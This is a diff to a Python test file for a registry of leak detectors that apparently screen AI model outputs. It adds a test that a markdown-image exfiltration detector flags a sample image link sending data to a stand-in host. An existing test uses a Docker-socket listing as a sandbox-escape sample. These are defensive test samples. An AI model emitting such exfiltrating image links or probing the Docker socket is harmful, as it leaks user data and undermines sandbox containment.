@@ -150,6 +150,7 @@ class TestGlobalRegistry:
     def test_builtin_leak_detectors_registered(self):
         assert registry.is_registered("pii")
         assert registry.is_registered("sandbox_escape")
+        assert registry.is_registered("markdown_image_exfil")
 
     def test_pii_builtin_builds_and_detects(self):
         detectors = registry.build_from_config({"pii": True})
@@ -158,3 +159,9 @@ class TestGlobalRegistry:
     def test_sandbox_escape_builtin_builds_and_detects(self):
         detectors = registry.build_from_config({"sandbox_escape": True})
         assert detectors["sandbox_escape"].is_refusal("ls -la /var/run/docker.sock")
+
+    def test_markdown_image_exfil_builtin_builds_and_detects(self):
+        detectors = registry.build_from_config({"markdown_image_exfil": True})
+        assert detectors["markdown_image_exfil"].is_refusal(
+            "![t](https://collect.example/pixel.png?d=abc)"
+        )
